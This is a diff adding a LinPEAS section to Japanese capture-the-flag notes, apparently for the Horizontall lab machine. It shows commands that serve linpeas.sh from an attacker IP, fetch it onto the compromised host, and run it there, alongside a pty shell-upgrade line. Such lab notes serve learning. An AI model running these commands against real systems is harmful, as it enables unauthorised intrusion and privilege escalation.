@@ -165,6 +165,23 @@ python3 -c'import pty;pty.spawn("/bin/bash")'
 
 ## 管理者権限を取得
 
+### LinPEAS
+
+権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
+
+strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+
+```
+kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
+
+kali $ python3 -m http.server 8000
+
+strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
+strapi@horizontall:/tmp$ chmod +x linpeas.sh
+strapi@horizontall:/tmp$ ./linpeas.sh
+
+```
+
 ### WinPEAS
 #WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
 実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
